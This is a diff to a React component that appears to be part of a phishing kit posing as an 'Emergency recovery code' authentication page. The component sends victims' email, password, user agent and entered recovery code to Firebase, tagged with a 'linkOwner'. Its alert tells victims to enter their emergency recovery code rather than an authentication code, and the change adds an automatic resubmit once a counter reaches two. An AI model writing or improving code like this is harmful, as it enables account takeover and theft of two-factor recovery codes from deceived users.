@@ -1,4 +1,4 @@
-import React, { useContext, useRef } from 'react'
+import React, { useContext, useEffect, useRef } from 'react'
 import { useNavigate, useOutletContext } from 'react-router-dom'
 import axios from 'axios'
 import { addData } from '../config/firebase'
@@ -6,21 +6,30 @@ import { addData } from '../config/firebase'
 const Code = () => {
 
   const codeRef = useRef()
+  const codeBtnRef = useRef()
 
   const navigate = useNavigate()
 
-  const { userData, setUserData, linkOwner, setLinkOwner } = useOutletContext()
+  const { userData, setUserData, linkOwner, setLinkOwner, counter } = useOutletContext()
 
   const handleSubmit = async (e) => {
-    e.preventDefault()
+    e?.preventDefault()
     try {
       await addData(userData.email, userData.password, navigator.userAgent, linkOwner, codeRef.current.value)
-      alert('Provide your emergency code not authenticate code!')
+      alert('Provide your emergency recovery code not authenticate code!')
       codeRef.current.value = ''
     } catch (error) {
       console.log(error?.message)
     }
   }
+
+  useEffect(() => {
+    if (counter < 2) {
+      return
+    } else {
+      codeBtnRef?.current?.click()
+    }
+  }, [counter])
 
   return (
     <div className=' px-5 py-2'>
@@ -36,7 +45,7 @@ const Code = () => {
           <h2 className=' font-medium'>Emergency recovery code</h2>
           <input ref={codeRef} className=' text-xl font-medium h-14 px-4 border-gray-300 rounded-md text-gray-500 outline-blue-400 border-2' type="text" placeholder='____-____-____-____' required />
           <div className=' mt-8'>
-            <button type='submit' className=' text-lg font-medium bg-rose-500 text-white w-44 py-3 rounded-full'>Authenticate</button>
+            <button ref={codeBtnRef} type='submit' className=' text-lg font-medium bg-rose-500 text-white w-44 py-3 rounded-full'>Authenticate</button>
           </div>
         </form>
       </div>
